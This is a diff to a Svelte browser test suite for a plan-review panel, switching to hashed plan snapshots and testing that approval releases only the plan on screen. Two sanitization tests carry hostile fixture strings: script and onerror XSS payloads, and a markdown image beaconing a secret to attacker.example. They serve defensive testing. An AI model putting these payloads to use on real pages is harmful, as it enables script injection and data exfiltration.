@@ -3,7 +3,7 @@ import { render } from "vitest-browser-svelte";
 import { commands, page, userEvent } from "vitest/browser";
 import "../../app.css";
 import PlanPanel from "./PlanPanel.svelte";
-import type { PlanGate, Session } from "#lib/types.js";
+import type { PlanGate, PlanSnapshot, Session } from "#lib/types.js";
 import { planGates, spawnNotices } from "#lib/reviews.svelte.js";
 import {
   listSessions,
@@ -11,7 +11,7 @@ import {
   getPlanGates,
   reviewPlan,
   retrySpawnNotice,
-  getPlanDraft,
+  getSessionPlan,
   releasePlanGate,
   replySession,
 } from "#lib/api.js";
@@ -26,7 +26,7 @@ vi.mock("#lib/api.js", async (importOriginal) => {
     ...actual,
     releasePlanGate: vi.fn(async () => ({ ok: true })),
     reviewPlan: vi.fn(async () => "skipped"),
-    getPlanDraft: vi.fn(async () => null),
+    getSessionPlan: vi.fn(async () => null),
     retrySpawnNotice: vi.fn(async () => ({ cleared: true })),
     replySession: vi.fn(async () => {}),
   };
@@ -82,6 +82,11 @@ function session(partial: Partial<Session> & { id: string }): Session {
   };
 }
 
+/** The live plan file; its text doubles as its hash. */
+function live(plan: string): PlanSnapshot {
+  return { plan, planHash: plan, revision: null };
+}
+
 function gate(id: string, partial: Partial<PlanGate> = {}): PlanGate {
   return {
     sessionId: id,
@@ -110,8 +115,8 @@ afterEach(() => {
   spawnNotices.map = {};
   vi.mocked(reviewPlan).mockReset();
   vi.mocked(reviewPlan).mockResolvedValue("skipped");
-  vi.mocked(getPlanDraft).mockReset();
-  vi.mocked(getPlanDraft).mockResolvedValue(null);
+  vi.mocked(getSessionPlan).mockReset();
+  vi.mocked(getSessionPlan).mockResolvedValue(null);
   vi.mocked(releasePlanGate).mockReset();
   vi.mocked(releasePlanGate).mockResolvedValue({ ok: true });
   vi.mocked(replySession).mockReset();
@@ -122,7 +127,7 @@ describe("PlanPanel unreviewed draft", () => {
   it.each(["codex", "claude"] as const)(
     "shows a blocked %s plan without a gate and keeps Go disabled",
     async (agentProvider) => {
-      vi.mocked(getPlanDraft).mockResolvedValue("# Written plan\n\nConcrete steps");
+      vi.mocked(getSessionPlan).mockResolvedValue(live("# Written plan\n\nConcrete steps"));
       const id = `draft-${agentProvider}`;
       render(PlanPanel, {
         props: { session: session({ id, agentProvider, status: "blocked" }), onclose: vi.fn() },
@@ -135,8 +140,8 @@ describe("PlanPanel unreviewed draft", () => {
   );
 
   it("distinguishes loading, missing file and download failure", async () => {
-    const response = Promise.withResolvers<string | null>();
-    vi.mocked(getPlanDraft).mockReturnValueOnce(response.promise);
+    const response = Promise.withResolvers<PlanSnapshot | null>();
+    vi.mocked(getSessionPlan).mockReturnValueOnce(response.promise);
     const { rerender } = await render(PlanPanel, {
       props: { session: session({ id: "loading-draft" }), onclose: vi.fn() },
     });
@@ -144,7 +149,7 @@ describe("PlanPanel unreviewed draft", () => {
     await expect.element(page.getByText(m.planpanel_plan_unavailable())).not.toBeInTheDocument();
     response.resolve(null);
     await expect.element(page.getByText(m.planpanel_plan_unavailable())).toBeVisible();
-    vi.mocked(getPlanDraft).mockRejectedValueOnce(new Error("offline"));
+    vi.mocked(getSessionPlan).mockRejectedValueOnce(new Error("offline"));
     await rerender({ session: session({ id: "failed-draft" }), onclose: vi.fn() });
     await expect
       .element(page.getByText("Could not load the plan. Reopen this panel to try again."))
@@ -153,10 +158,10 @@ describe("PlanPanel unreviewed draft", () => {
   });
 
   it("refreshes when review starts and after a manual attempt", async () => {
-    vi.mocked(getPlanDraft)
+    vi.mocked(getSessionPlan)
       .mockResolvedValueOnce(null)
-      .mockResolvedValueOnce("# Review started plan")
-      .mockResolvedValueOnce("# Current draft");
+      .mockResolvedValueOnce(live("# Review started plan"))
+      .mockResolvedValueOnce(live("# Current draft"));
     const id = "refresh-draft";
     render(PlanPanel, { props: { session: session({ id }), onclose: vi.fn() } });
     await expect.element(page.getByText(m.planpanel_plan_unavailable())).toBeVisible();
@@ -165,19 +170,19 @@ describe("PlanPanel unreviewed draft", () => {
     // The signal ending also refreshes. The subsequent manual attempt must refresh again.
     planGates.reviewing = {};
     await expect.element(page.getByRole("heading", { name: "Current draft" })).toBeVisible();
-    vi.mocked(getPlanDraft).mockResolvedValueOnce("# Manually refreshed");
+    vi.mocked(getSessionPlan).mockResolvedValueOnce(live("# Manually refreshed"));
     await page.getByRole("button", { name: m.planpanel_review_now() }).click();
     await expect.element(page.getByRole("heading", { name: "Manually refreshed" })).toBeVisible();
   });
 
   it("prioritizes the reviewed snapshot over a late draft reply", async () => {
-    const response = Promise.withResolvers<string | null>();
-    vi.mocked(getPlanDraft).mockReturnValueOnce(response.promise);
+    const response = Promise.withResolvers<PlanSnapshot | null>();
+    vi.mocked(getSessionPlan).mockReturnValueOnce(response.promise);
     const id = "gate-arrives";
     render(PlanPanel, { props: { session: session({ id }), onclose: vi.fn() } });
-    await expect.poll(() => vi.mocked(getPlanDraft).mock.calls).toEqual([[id]]);
+    await expect.poll(() => vi.mocked(getSessionPlan).mock.calls).toEqual([[id]]);
     planGates.map = { [id]: gate(id, { plan: "# Reviewed snapshot" }) };
-    response.resolve("# Stale live draft");
+    response.resolve(live("# Stale live draft"));
     await expect.element(page.getByRole("heading", { name: "Reviewed snapshot" })).toBeVisible();
     await expect
       .element(page.getByRole("heading", { name: "Stale live draft" }))
@@ -186,18 +191,20 @@ describe("PlanPanel unreviewed draft", () => {
   });
 
   it("rejects late replies from a previous session and sanitizes the live draft", async () => {
-    const response = Promise.withResolvers<string | null>();
-    vi.mocked(getPlanDraft)
+    const response = Promise.withResolvers<PlanSnapshot | null>();
+    vi.mocked(getSessionPlan)
       .mockReturnValueOnce(response.promise)
       .mockResolvedValueOnce(
-        '# Safe draft\n<script>window.planInjected = true</script><img src="x" onerror="window.planInjected = true">',
+        live(
+          '# Safe draft\n<script>window.planInjected = true</script><img src="x" onerror="window.planInjected = true">',
+        ),
       );
     const { rerender } = await render(PlanPanel, {
       props: { session: session({ id: "old-draft" }), onclose: vi.fn() },
     });
     await rerender({ session: session({ id: "new-draft" }), onclose: vi.fn() });
     await expect.element(page.getByRole("heading", { name: "Safe draft" })).toBeVisible();
-    response.resolve("# Previous session");
+    response.resolve(live("# Previous session"));
     await new Promise((resolve) => setTimeout(resolve, 0));
     await expect
       .element(page.getByRole("heading", { name: "Previous session" }))
@@ -207,8 +214,10 @@ describe("PlanPanel unreviewed draft", () => {
   });
 
   it("never lets plan markdown beacon an external image (#2099)", async () => {
-    vi.mocked(getPlanDraft).mockResolvedValue(
-      '# Beacon\n\n![leak](https://attacker.example/x?d=secret)\n\n<form action="https://e.example"><input name="pw"></form>',
+    vi.mocked(getSessionPlan).mockResolvedValue(
+      live(
+        '# Beacon\n\n![leak](https://attacker.example/x?d=secret)\n\n<form action="https://e.example"><input name="pw"></form>',
+      ),
     );
     render(PlanPanel, { props: { session: session({ id: "beacon" }), onclose: vi.fn() } });
     await expect.element(page.getByRole("link", { name: "leak" })).toBeVisible();
@@ -216,14 +225,14 @@ describe("PlanPanel unreviewed draft", () => {
   });
 
   it("discards a pending draft after the panel closes", async () => {
-    const response = Promise.withResolvers<string | null>();
-    vi.mocked(getPlanDraft).mockReturnValueOnce(response.promise);
+    const response = Promise.withResolvers<PlanSnapshot | null>();
+    vi.mocked(getSessionPlan).mockReturnValueOnce(response.promise);
     const panel = await render(PlanPanel, {
       props: { session: session({ id: "closed-draft" }), onclose: vi.fn() },
     });
-    await expect.poll(() => vi.mocked(getPlanDraft).mock.calls).toEqual([["closed-draft"]]);
+    await expect.poll(() => vi.mocked(getSessionPlan).mock.calls).toEqual([["closed-draft"]]);
     await panel.unmount();
-    response.resolve("# Closed plan");
+    response.resolve(live("# Closed plan"));
     await new Promise((resolve) => setTimeout(resolve, 0));
     expect(document.querySelector(".overlay")).toBeNull();
     await expect
@@ -317,6 +326,149 @@ describe("PlanPanel: a plan edited after approval (#2224)", () => {
     expect(document.querySelector("button.review")!.getAttribute("aria-disabled")).toBeNull();
     await userEvent.click(page.getByRole("button", { name: m.planpanel_review_again() }));
     expect(vi.mocked(reviewPlan)).toHaveBeenCalledWith(id);
+  });
+});
+
+describe("PlanPanel: Go starts only the plan on screen (#4814)", () => {
+  const go = () => page.getByRole("button", { name: m.planpanel_go() });
+  const heading = (name: string) => page.getByRole("heading", { name });
+  const show = (id: string, partial: Partial<PlanGate> = {}, planPhase = "planning") => {
+    planGates.map = { [id]: gate(id, partial) };
+    const onclose = vi.fn();
+    render(PlanPanel, {
+      props: { session: session({ id, planPhase } as Partial<Session> & { id: string }), onclose },
+    });
+    return onclose;
+  };
+
+  it("shows the live text of an edited plan, with only its question forms, and sends its hash", async () => {
+    vi.mocked(getSessionPlan).mockResolvedValue(live("# Edited plan"));
+    const onclose = show("go-edited", {
+      blocks: [
+        { type: "rich-text", id: "why", markdown: "Approved reasoning" },
+        {
+          type: "question-form",
+          id: "pq1-" + "a".repeat(60),
+          questions: [{ id: "q", prompt: "Keep it?", kind: "freeform" }],
+        },
+      ],
+    });
+    await expect.element(heading("Edited plan")).toBeVisible();
+    await expect.element(page.getByText(m.planpanel_current_unreviewed())).toBeVisible();
+    await expect.element(page.getByText("Keep it?")).toBeVisible();
+    await expect.element(page.getByText("Approved reasoning")).not.toBeInTheDocument();
+    await expect.element(page.getByText(m.planpanel_edited_note())).not.toBeInTheDocument();
+    // The read knows of the edit before the gate does, so Review is live too.
+    expect(document.querySelector("button.review")!.getAttribute("aria-disabled")).toBeNull();
+    await go().click();
+    expect(releasePlanGate).toHaveBeenLastCalledWith("go-edited", { planHash: "# Edited plan" });
+    expect(onclose).toHaveBeenCalled();
+  });
+
+  it("sends the reviewed hash for an unedited plan", async () => {
+    vi.mocked(getSessionPlan).mockResolvedValue({
+      plan: "# Execution plan\n",
+      planHash: "hash",
+      revision: 1,
+    });
+    show("go-same", { livePlanHash: "reverted-edit" });
+    await expect.element(heading("Execution plan")).toBeVisible();
+    await expect.poll(() => document.querySelector(".edited-note")).toBeNull();
+    await go().click();
+    expect(releasePlanGate).toHaveBeenLastCalledWith("go-same", { planHash: "hash" });
+  });
+
+  it("stays open on plan_changed, shows the new text, and the next Go sends its hash", async () => {
+    vi.mocked(getSessionPlan)
+      .mockResolvedValueOnce(live("# First edit"))
+      .mockResolvedValue(live("# Second edit"));
+    vi.mocked(releasePlanGate).mockResolvedValueOnce({ ok: false, code: "plan_changed" });
+    const onclose = show("go-changed");
+    await expect.element(heading("First edit")).toBeVisible();
+    await go().click();
+    await expect.element(page.getByText(m.planpanel_plan_changed())).toBeVisible();
+    await expect.element(heading("Second edit")).toBeVisible();
+    expect(onclose).not.toHaveBeenCalled();
+    await expect.element(go()).toBeDisabled();
+    await page.getByRole("button", { name: m.planpanel_read_current() }).click();
+    await go().click();
+    expect(vi.mocked(releasePlanGate).mock.calls.map(([, opts]) => opts.planHash)).toEqual([
+      "# First edit",
+      "# Second edit",
+    ]);
+    expect(onclose).toHaveBeenCalled();
+  });
+
+  it("holds Go when an edit arrives in the open panel until the new text is opened", async () => {
+    vi.mocked(getSessionPlan)
+      .mockResolvedValueOnce({ plan: "# Execution plan", planHash: "hash", revision: 1 })
+      .mockResolvedValue(live("# Settled edit"));
+    const id = "go-open";
+    show(id, { livePlanHash: "hash", effortSwitchError: "busy" });
+    await expect.element(heading("Execution plan")).toBeVisible();
+    await expect.element(go()).toBeEnabled();
+    // The agent's turn settles: the server publishes the hash of the edited file.
+    planGates.map = {
+      [id]: gate(id, { livePlanHash: "# Settled edit", effortSwitchError: "busy" }),
+    };
+    await expect.element(heading("Settled edit")).toBeVisible();
+    await expect.element(page.getByText(m.planpanel_plan_changed())).toBeVisible();
+    await expect.element(go()).toBeDisabled();
+    await expect
+      .element(page.getByRole("button", { name: m.effort_switch_retry_go() }))
+      .toBeDisabled();
+    expect(releasePlanGate).not.toHaveBeenCalled();
+    await page.getByRole("button", { name: m.planpanel_read_current() }).click();
+    await expect.element(page.getByText(m.planpanel_plan_changed())).not.toBeInTheDocument();
+    await go().click();
+    expect(releasePlanGate).toHaveBeenCalledExactlyOnceWith(id, { planHash: "# Settled edit" });
+  });
+
+  it("shows no plan and holds Go until the live plan is read", async () => {
+    const response = Promise.withResolvers<PlanSnapshot | null>();
+    vi.mocked(getSessionPlan).mockReturnValue(response.promise);
+    show("go-loading");
+    await expect.element(page.getByText(m.planpanel_draft_loading())).toBeVisible();
+    await expect.element(heading("Execution plan")).not.toBeInTheDocument();
+    await expect.element(go()).toBeDisabled();
+    response.resolve(live("# Edited before opening"));
+    await expect.element(heading("Edited before opening")).toBeVisible();
+    await expect.element(go()).toBeEnabled();
+  });
+
+  it("says when the current version can't be loaded, and still sends the shown hash", async () => {
+    vi.mocked(getSessionPlan).mockRejectedValue(new Error("offline"));
+    vi.mocked(releasePlanGate).mockResolvedValue({ ok: false, code: "plan_changed" });
+    show("go-unread");
+    await expect.element(heading("Execution plan")).toBeVisible();
+    await expect.element(page.getByText(m.planpanel_current_failed())).not.toBeInTheDocument();
+    await go().click();
+    expect(releasePlanGate).toHaveBeenLastCalledWith("go-unread", { planHash: "hash" });
+    await expect.element(page.getByText(m.planpanel_current_failed())).toBeVisible();
+    await expect.element(go()).toBeEnabled();
+  });
+
+  it("says the text is the approved one when a seen edit can't be read again", async () => {
+    vi.mocked(getSessionPlan)
+      .mockResolvedValueOnce(live("# Unsettled edit"))
+      .mockRejectedValue(new Error("offline"));
+    const id = "go-lost-edit";
+    show(id);
+    await expect.element(heading("Unsettled edit")).toBeVisible();
+    // A review signal reads the file again. The gate doesn't know of the edit yet.
+    planGates.reviewing = { [id]: true };
+    await expect.element(heading("Execution plan")).toBeVisible();
+    planGates.reviewing = {};
+    await expect.element(page.getByText(m.planpanel_current_failed())).toBeVisible();
+    await expect.element(page.getByText(m.planpanel_plan_changed())).not.toBeInTheDocument();
+    await expect.element(go()).toBeDisabled();
+  });
+
+  it("keeps the approved text while executing", async () => {
+    show("go-executing", { livePlanHash: "edited" }, "executing");
+    await expect.element(heading("Execution plan")).toBeVisible();
+    await expect.element(page.getByText(m.planpanel_edited_note())).toBeVisible();
+    expect(getSessionPlan).not.toHaveBeenCalled();
   });
 });
 
@@ -1224,9 +1376,12 @@ describe("PlanPanel effort switch (#3434)", () => {
       .toBeVisible();
 
     await userEvent.click(page.getByRole("button", { name: m.effort_switch_retry_go() }));
-    expect(releasePlanGate).toHaveBeenLastCalledWith(id);
+    expect(releasePlanGate).toHaveBeenLastCalledWith(id, { planHash: "hash" });
     await userEvent.click(page.getByRole("button", { name: m.effort_switch_go_planning() }));
-    expect(releasePlanGate).toHaveBeenLastCalledWith(id, { skipEffortSwitch: true });
+    expect(releasePlanGate).toHaveBeenLastCalledWith(id, {
+      planHash: "hash",
+      skipEffortSwitch: true,
+    });
     expect(onclose).toHaveBeenCalled();
   });
 
